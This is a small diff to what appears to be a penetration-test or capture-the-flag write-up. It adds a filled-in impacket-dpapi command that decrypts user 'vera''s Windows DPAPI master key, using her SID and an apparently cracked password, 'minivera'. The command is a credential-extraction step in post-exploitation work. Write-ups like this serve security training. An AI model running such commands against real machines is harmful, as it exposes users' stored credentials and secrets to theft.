@@ -64,6 +64,12 @@ impacket-dpapi masterkey \
   -sid "<VERA_SID>" \
   -password "<CRACKED_PASSWORD>"
 ```
+```bash
+impacket-dpapi masterkey \
+-file "Users/vera/AppData/Roaming/Microsoft/Protect/S-1-5-21-2529683458-431225740-1723070931-1000/c90719ef-5b98-474e-b934-136d606a702a" \
+-sid "S-1-5-21-2529683458-431225740-1723070931-1000" \
+-password "minivera"
+```
 
 - **Decrypted Master Key:** `<INSERT_MASTER_KEY_HEX>`
 
